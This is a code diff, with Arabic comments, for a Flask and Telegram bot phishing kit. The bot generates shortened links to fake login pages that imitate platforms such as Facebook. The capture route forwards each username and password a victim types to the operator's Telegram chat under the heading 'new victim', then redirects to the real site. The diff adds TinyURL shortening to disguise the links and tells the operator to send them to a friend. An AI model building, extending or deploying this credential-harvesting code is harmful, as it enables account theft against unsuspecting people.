@@ -2,6 +2,7 @@ import os
 import json
 import base64
 import threading
+import requests
 from datetime import datetime
 from flask import Flask, request, render_template_string, redirect
 import telebot
@@ -21,37 +22,47 @@ PLATFORMS = {
 }
 
 # ================= كود البوت =================
-def encode_payload(page, victim, chat_id):
-    data = {"page": page, "victim": victim, "chat_id": chat_id, "time": datetime.now().isoformat()}
+def encode_payload(page, chat_id):
+    data = {"page": page, "chat_id": chat_id, "time": datetime.now().isoformat()}
     return base64.urlsafe_b64encode(json.dumps(data, ensure_ascii=False).encode()).decode()
 
 def decode_payload(t):
     try: return json.loads(base64.urlsafe_b64decode(t.encode()).decode())
     except: return None
 
+def shorten_url(url):
+    try:
+        res = requests.get(f"https://tinyurl.com/api-create.php?url={url}", timeout=5)
+        if res.status_code == 200:
+            return res.text
+    except:
+        pass
+    return url
+
 @bot.message_handler(commands=["start"])
 def start(m):
     kb = ReplyKeyboardMarkup(resize_keyboard=True, row_width=2)
     for key, info in PLATFORMS.items():
         kb.add(KeyboardButton(key.capitalize()))
-    bot.send_message(m.chat.id, "🎭 <b>اختر المنصة من الأزرار:</b>", parse_mode="HTML", reply_markup=kb)
+    bot.send_message(m.chat.id, "🎭 <b>اختر المنصة من الأزرار لتوليد الرابط فوراً:</b>", parse_mode="HTML", reply_markup=kb)
 
+# هنا صار يولّد الرابط علطول بمجرد ما يضغط على الزر
 @bot.message_handler(func=lambda m: m.text.lower() in PLATFORMS)
 def choose_platform(m):
     page = m.text.lower()
-    msg = bot.send_message(m.chat.id, f"✅ اخترت: <b>{PLATFORMS[page]['name']}</b>\n\n✏️ اكتب الآن <b>اسم الشخص</b>:", parse_mode="HTML")
-    bot.register_next_step_handler(msg, ask_victim, page)
-
-def ask_victim(m, page):
-    victim = m.text.strip()
-    token = encode_payload(page, victim, m.chat.id)
-    base_url = os.environ.get("RENDER_EXTERNAL_URL", "https://trollbot-bot.onrender.com")
-    link = f"{base_url}/p/{page}?t={token}"
+    token = encode_payload(page, m.chat.id)
     
-    text = f"🎭 <b>تم التوليد!</b>\n\n👤 الضحية: <b>{victim}</b>\n\n🔗 <code>{link}</code>"
+    base_url = os.environ.get("RENDER_EXTERNAL_URL", "https://trollbot-bot.onrender.com")
+    long_link = f"{base_url}/p/{page}?t={token}"
+    
+    msg = bot.send_message(m.chat.id, "⏳ جاري توليد واختصار الرابط...")
+    short_link = shorten_url(long_link)
+    
+    text = f"🎭 <b>تم التوليد!</b>\n\n📱 المنصة: <b>{PLATFORMS[page]['name']}</b>\n\n🔗 <code>{short_link}</code>\n\n📋 انسخ الرابط وأرسله لصديقك."
+    
     kb = InlineKeyboardMarkup()
-    kb.add(InlineKeyboardButton("📋 فتح الرابط", url=link))
-    bot.send_message(m.chat.id, text, parse_mode="HTML", reply_markup=kb)
+    kb.add(InlineKeyboardButton("📋 فتح الرابط", url=short_link))
+    bot.edit_message_text(chat_id=m.chat.id, message_id=msg.message_id, text=text, parse_mode="HTML", reply_markup=kb)
 
 # ================= الصفحة =================
 @app.route("/p/<platform>")
@@ -60,7 +71,6 @@ def show_platform(platform):
     info = PLATFORMS[platform]
     token = request.args.get("t", "")
     
-    # التصميم النظيف مع سكربت التحقق
     html = f"""
     <html dir="ltr"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>{info['name']}</title>
     <style>body{{background:{info['bg']};font-family:Arial,sans-serif;display:flex;flex-direction:column;justify-content:center;align-items:center;height:100vh;margin:0}}
@@ -111,12 +121,11 @@ def capture():
     data = decode_payload(token) or {}
     page = data.get("page", "facebook")
     
-    # إرسال البيانات للبوت
-    msg = f"🎭 <b>ضحية جديدة!</b>\n\n👤 الاسم: <b>{data.get('victim','?')}</b>\n📱 المنصة: <b>{PLATFORMS.get(page, {}).get('name', page)}</b>\n📝 كتب: <code>{user}</code>\n🔑 الباسوورد: <code>{pwd}</code>"
+    # تعدلنا الرسالة عشان ما فيها اسم
+    msg = f"🎭 <b>ضحية جديدة!</b>\n\n📱 المنصة: <b>{PLATFORMS.get(page, {}).get('name', page)}</b>\n📝 كتب: <code>{user}</code>\n🔑 الباسوورد: <code>{pwd}</code>"
     target = data.get("chat_id")
     if target: bot.send_message(target, msg, parse_mode="HTML")
     
-    # هنا الحركة الجديدة: صفحة نجاح احترافية
     real_url = PLATFORMS.get(page, {}).get("real_url", "https://google.com")
     platform_name = PLATFORMS.get(page, {}).get("name", "المنصة")
     
